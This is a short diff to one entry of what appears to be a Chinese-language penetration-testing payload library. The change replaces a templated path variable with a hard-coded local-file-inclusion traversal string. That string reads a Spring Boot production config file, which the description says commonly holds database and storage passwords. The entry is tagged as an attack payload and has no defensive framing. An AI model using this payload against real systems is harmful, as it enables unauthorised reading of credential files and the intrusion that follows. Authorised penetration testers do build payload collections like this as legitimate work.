@@ -184,10 +184,10 @@
       "id": "lfi-spring-config",
       "title": "读取 Spring 配置",
       "category": "日志与配置",
-      "code": "{{path}}",
-      "desc": "Spring Boot 生产配置常包含数据库与对象存储口令，默认示例为 application-prod.yml，需按实际路径调整。",
+      "code": "../../../../../../opt/app/config/application-prod.yml",
+      "desc": "Spring Boot 生产配置常包含数据库与对象存储口令；按常见部署目录向上穿越读取，实际路径需按目标调整。",
       "tags": ["lfi", "spring", "config"],
-      "vars": [{ "name": "path", "label": "配置文件路径", "placeholder": "../../../../../../opt/app/config/application-prod.yml", "example": "../../../../../../opt/app/config/application-prod.yml" }],
+      "vars": [],
       "risk": "attack",
       "source": "通用渗透测试经验"
     },
